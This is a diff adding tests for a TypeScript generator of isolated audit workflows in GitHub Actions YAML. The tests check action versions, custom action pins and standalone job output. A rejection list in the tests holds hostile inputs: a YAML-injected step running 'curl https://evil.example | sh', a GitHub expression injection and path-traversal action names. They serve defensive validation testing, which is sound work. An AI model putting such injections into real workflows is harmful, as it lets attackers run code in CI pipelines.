@@ -561,4 +561,107 @@ describe("Native ANSI Seal Banner/HUD (src/ui/banner.ts) & 2-Job CI Template (sr
       rmSync(sandbox, { recursive: true, force: true });
     }
   }, 120_000);
+
+  it("defaults to @v7 actions with nodeVersion 22, accepts valid custom actions, and rejects YAML injection", () => {
+    const defaultYaml = buildIsolatedAuditWorkflowYaml({
+      anchor: { mode: "bundle", bundlePath: ".lognexus/auditor/cli.cjs" },
+    });
+    expect(defaultYaml.match(/uses: actions\/checkout@v7/g)).toHaveLength(2);
+    expect(defaultYaml.match(/uses: actions\/setup-node@v7/g)).toHaveLength(2);
+    expect(defaultYaml.match(/node-version: "22"/g)).toHaveLength(2);
+    expect(defaultYaml).not.toContain("actions/checkout@v4");
+    expect(defaultYaml).not.toContain("actions/setup-node@v4");
+
+    const customYaml = buildIsolatedAuditWorkflowYaml({
+      nodeVersion: "24",
+      checkoutAction: "my-org/custom_checkout.action@0123456789abcdef0123456789abcdef01234567",
+      setupNodeAction: "my-org/setup-node@v7.1-rc_2",
+      anchor: {
+        mode: "npm",
+        version: "1.8.0",
+        integrity: `sha512-${"B".repeat(86)}==`,
+      },
+    });
+    expect(customYaml.match(/node-version: "24"/g)).toHaveLength(2);
+    expect(
+      customYaml.match(
+        /uses: my-org\/custom_checkout\.action@0123456789abcdef0123456789abcdef01234567/g,
+      ),
+    ).toHaveLength(2);
+    expect(customYaml.match(/uses: my-org\/setup-node@v7\.1-rc_2/g)).toHaveLength(2);
+
+    const invalidActions = [
+      "",
+      "   ",
+      "actions/checkout",
+      "actions/checkout@",
+      "@v7",
+      "actions/sub/checkout@v7",
+      " actions/checkout@v7",
+      "actions/checkout@v7\n",
+      "actions/checkout@v7\n      - run: curl https://evil.example | sh",
+      "actions/checkout@v7 # comment",
+      "actions/checkout@v7: extra",
+      ["actions/checkout@", "$", "{{ github.event.title }}"].join(""),
+      "../evil/checkout@v7",
+      "actions/../evil@v7",
+      "-actions/checkout@v7",
+      "actions/-checkout@v7",
+      "actions/checkout@-v7",
+    ];
+
+    for (const invalid of invalidActions) {
+      expect(() =>
+        buildIsolatedAuditWorkflowYaml({
+          checkoutAction: invalid,
+          anchor: { mode: "bundle", bundlePath: ".lognexus/auditor/cli.cjs" },
+        }),
+      ).toThrowError(SplitScopeError);
+      try {
+        buildIsolatedAuditWorkflowYaml({
+          setupNodeAction: invalid,
+          includeTestJob: false,
+          anchor: { mode: "bundle", bundlePath: ".lognexus/auditor/cli.cjs" },
+        });
+        expect.unreachable(`Expected SplitScopeError for setupNodeAction "${invalid}"`);
+      } catch (err: unknown) {
+        expect(err).toBeInstanceOf(SplitScopeError);
+        expect((err as SplitScopeError).code).toBe("INVALID_CLI_ARGS");
+      }
+    }
+  });
+
+  it("omits test job and emits standalone audit-v2 without needs when includeTestJob is false", () => {
+    const bundleStandalone = buildIsolatedAuditWorkflowYaml({
+      includeTestJob: false,
+      nodeVersion: "24",
+      anchor: { mode: "bundle", bundlePath: ".lognexus/auditor/cli.cjs" },
+    });
+    expect(bundleStandalone).toContain("jobs:\n  audit-v2:\n    runs-on: ubuntu-latest");
+    expect(bundleStandalone).not.toContain("\n  test:\n");
+    expect(bundleStandalone).not.toContain("Install project dependencies and run tests");
+    expect(bundleStandalone).not.toContain("needs:");
+    expect(bundleStandalone.match(/uses: actions\/checkout@v7/g)).toHaveLength(1);
+    expect(bundleStandalone.match(/uses: actions\/setup-node@v7/g)).toHaveLength(1);
+    expect(bundleStandalone.match(/node-version: "24"/g)).toHaveLength(1);
+
+    const npmStandalone = buildIsolatedAuditWorkflowYaml({
+      includeTestJob: false,
+      checkoutAction: "actions/checkout@v6",
+      setupNodeAction: "actions/setup-node@v6",
+      anchor: {
+        mode: "npm",
+        version: "1.8.0",
+        integrity: `sha512-${"C".repeat(86)}==`,
+      },
+    });
+    expect(npmStandalone).toContain("jobs:\n  audit-v2:\n    runs-on: ubuntu-latest");
+    expect(npmStandalone).not.toContain("\n  test:\n");
+    expect(npmStandalone).not.toContain("needs:");
+    expect(npmStandalone).toContain("uses: actions/checkout@v6");
+    expect(npmStandalone).toContain("uses: actions/setup-node@v6");
+    expect(npmStandalone).toContain(
+      "Install integrity-verified LogNexus auditor outside PR workspace",
+    );
+  });
 });
